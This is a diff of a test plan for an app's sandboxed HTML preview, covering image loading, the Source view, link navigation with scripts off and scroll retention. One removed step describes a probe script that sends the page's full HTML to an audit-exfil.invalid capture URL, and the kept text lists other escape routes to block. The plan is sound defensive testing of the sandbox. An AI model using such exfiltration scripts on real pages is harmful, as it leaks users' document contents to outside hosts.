@@ -21,63 +21,35 @@ printf '<svg xmlns="http://www.w3.org/2000/svg" width="48" height="48"><rect wid
 printf '<!doctype html><html><body><h1>Preview heading</h1><img src="logo.svg" alt="Preview logo"><img src="missing.png" alt="Missing picture"></body></html>\n' > "$REPO/page.html"
 ```
 
-### 1. The page previews with its local image and names the one it could not load
+### 1. The preview, its missing files and its source
 
-1. Navigate to `/`, click button `Side panel`, click tab `Files`
-   Expect: treeitems "page.html" and "logo.svg".
-2. Click treeitem `page.html`
-   Expect: the sheet closes; tab "page.html" selected; tab "Preview" selected (`[selected]`) and tab "Source"; status "Not loaded: missing.png" (it names `missing.png` only, never `logo.svg`); an iframe titled "page.html HTML preview" (some accessibility snapshots omit its content).
-3. Capture a screenshot
-   Expect: the heading "Preview heading" and a teal 48 px square inside the frame.
-4. Inspect HTTP traffic
-   Expect: `GET /api/worktrees/<id>/text?path=page.html` answered 200 and `POST /api/worktrees/<id>/preview-assets` answered 200; a `GET /api/worktrees/<id>/preview-file` for `logo.svg` answered 200, and no media GET for `missing.png`.
+`files-html-preview.test.tsx` opens the page from Files, reads "Not loaded: missing.png", switches to Source, and covers an empty document, external resources and an HTTP LAN address.
 
-### 2. Switching to Source shows the markup instead of the preview
-
-1. Click tab `Source`
-   Expect: tab "Source" selected; the code shows `<!doctype html><html><body><h1>Preview heading</h1>…`; the "Not loaded" status and the iframe are gone.
-2. Click tab `Preview`
-   Expect: the `iframe` and the status about `missing.png` again.
+Not in the test: a screenshot shows the heading "Preview heading" and the teal 48 px square inside the frame, which some accessibility snapshots omit. `POST /api/worktrees/<id>/preview-assets` answers 200, and there is no media GET for `missing.png`.
 
 ### Observable proof
 
 Capture the missing.png notice, the teal logo and its streamed GET. Add a video larger than 10 MiB and verify playback, a seek and a 206 response. Source shows raw markup.
 
-Automated coverage: `files-html-preview.test.tsx`.
+### 2. Scripts cannot send the document through navigation or resources
 
-### 3. Scripts cannot send the document through navigation or resources
+`files-html-preview.e2e.ts` runs each way out of the page (location, HTTP, same host, a link, a refresh tag, fetch, an image, a frame) and checks that no request leaves, that local scripts work, that `parent.document` throws, that changing the appearance does not run scripts again, and that returning from Source starts a fresh document.
 
-1. Before opening a probe, intercept `https://audit-exfil.invalid/**`, `http://audit-exfil.invalid/**` and the disposable app origin's `/preview-capture` path in the browser context. Fulfill locally or abort; record only whether each request was a navigation and contained the synthetic marker. Never send real repository content to an external destination.
-2. Create `preview-probe.html` with the synthetic heading `AUDIT_ONLY_CONTENT` and an inline script assigning `location.href` to `https://audit-exfil.invalid/capture?d=` plus `encodeURIComponent(document.documentElement.outerHTML)`. Open it through Files.
-   Expect: zero destination requests and a browser CSP refusal for `frame-src 'none'`. A navigation attempt can replace the inner document with the browser's blocked page; Source and Preview remain available to inspect or reopen it.
-3. Repeat with `location.assign`, `location.replace`, HTTP, a same-host `/preview-capture` destination, a link click and a dynamically inserted refresh meta tag.
-   Expect: zero destination requests for every attempt.
-4. Open a benign interactive document with an inline button handler and an inlined local JavaScript file. Click the button.
-   Expect: both scripts run, the button changes its label and reading `parent.document` throws. Change between light and dark appearance: the document keeps its interaction state and does not execute its scripts again. Dynamically attempt an external image, `fetch` and an iframe.
-   Expect: image, connection and frame CSP violations, and zero destination requests.
-5. Switch to Source and back to Preview.
-   Expect: Source removes both frames and executes no script; Preview creates a fresh isolated document and its interaction works again.
-6. Repeat at 1440 and 414 pixels, light and dark, and against a production browser build. Separately run the desktop renderer with its actual response CSP; record restrictions inherited from that policy rather than assuming browser results apply. Android uses a native renderer with scripts disabled, blocked network loads and a request interceptor; verify its static preview and navigation separately with the mobile lifecycle.
+By hand, intercept `https://audit-exfil.invalid/**`, `http://audit-exfil.invalid/**` and the disposable app origin's `/preview-capture` path in the browser context before opening a probe. Fulfill locally or abort; record only whether each request was a navigation and contained the synthetic marker. Never send real repository content to an external destination.
 
-Automated navigation and interaction coverage: `files-html-preview.e2e.ts`.
+Not in the test: 1440 pixels, a production browser build and the desktop renderer with its actual response CSP; record restrictions inherited from that policy rather than assuming browser results apply. Android uses a native renderer with scripts disabled, blocked network loads and a request interceptor; verify its static preview and navigation separately with the mobile lifecycle.
 
-### 4. Repository links work with page scripts off
+### 3. Repository links work with page scripts off
 
-1. Add a source HTML page with a link to a second HTML page in the same repository and an inline script that changes its heading. Open the source page in Preview.
-2. Turn off Scripts and follow the link.
-   Expect: the source heading keeps its original text. The second page opens inside Preview and Back returns to the source.
-3. Repeat on an HTTP LAN address. In the automated browser fixture, remove `crypto.randomUUID` to exercise that browser capability.
-4. In Linux Porcelain Dev, repeat the link and Back steps. The Scripts control is absent, the page's own script stays inactive and a line says that scripts are off in the Mac app. A page without a script shows no such line.
+`files-html-preview-links.e2e.ts` turns Scripts off, follows a link inside Preview and goes Back, in a browser without `crypto.randomUUID`. `files-html-preview.e2e.ts` covers a linked file that cannot be read, with Back and Reload.
 
-Automated link coverage: `files-html-preview-links.e2e.ts`.
+Not in the tests: repeat on an HTTP LAN address. In Linux Porcelain Dev the Scripts control is absent, the page's own script stays inactive and a line says that scripts are off in the Mac app. A page without a script shows no such line.
 
-### 5. A rewrite keeps the reader's place
+### 4. A rewrite keeps the reader's place
 
-1. Open a page several screens tall in Preview, scroll to the middle and rewrite the file on disk with a different heading.
-   Expect: the old page stays until the new one is painted, no spinner or blank frame shows, and the new page sits at the same scroll position. Form input and script state start again.
-2. Open another tab and return. Expect: the same position.
+`files-html-preview.e2e.ts` rewrites a page of 100 rows and checks that the same row stays in view.
 
-Automated coverage: `files-html-preview.e2e.ts`.
+Not in the test: the old page stays until the new one is painted, with no spinner or blank frame, and form input and script state start again. Opening another tab and returning keeps the position.
 
 ## Gotchas
 
